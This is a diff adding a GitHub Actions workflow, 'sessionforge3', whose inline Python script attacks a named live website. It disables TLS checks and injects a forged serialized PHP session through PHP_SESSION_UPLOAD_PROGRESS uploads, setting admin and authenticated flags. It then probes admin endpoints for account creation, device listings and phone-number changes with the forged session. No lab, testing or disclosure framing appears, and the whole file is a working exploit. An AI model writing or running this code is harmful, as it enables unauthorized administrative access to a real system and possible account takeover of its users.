@@ -1,0 +1,27 @@
+name: sessionforge3
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: forge PHP session using persistent cookie jar
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3
+          urllib3.disable_warnings(); A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          s=requests.Session(); s.headers.update(H); s.verify=False
+          def out(tag,r): print(tag,r.status_code,len(r.content),s.cookies.get_dict(),repr(r.text[:3000]),flush=True)
+          out('BASE',s.get(A+'/private/check_table.php',timeout=12))
+          val='x|s:4:"temp";admin_logged_in|b:1;login|b:1;uid|i:1;authenticated|b:1;is_admin|b:1;auth_user|a:4:{s:6:"userid";i:1;s:7:"usrname";s:5:"admin";s:8:"authorty";s:9:"godfather";s:5:"email";s:0:"";}x'
+          for ep in ['/private/Eaod91328.php','/private/Eaod45071.php','/private/Eaod36921.php','/api/auth_check.php']:
+            data={'PHP_SESSION_UPLOAD_PROGRESS':val,'email':'x','token':'x','type':'listico','subcom':'load'}
+            files={'file':('x.txt',b'B'*8192,'text/plain')}
+            rr=s.post(A+ep,data=data,files=files,timeout=15)
+            out('UPLOAD '+ep,rr)
+          out('FORGED check_table',s.get(A+'/private/check_table.php',timeout=12))
+          out('FORGED add_hidden',s.get(A+'/private/add_hidden_field.php',timeout=12))
+          out('FORGED createacc',s.post(A+'/private/createacc.php',json={'action':'list'},timeout=12))
+          out('FORGED devices',s.post(A+'/api/EaodAllDevices.php',json={'page':1,'pageSize':2},timeout=12))
+          out('FORGED ChangePhone',s.post(A+'/api/ChangePhone.php',json={'usrname':'admin'},timeout=12))
+          PY
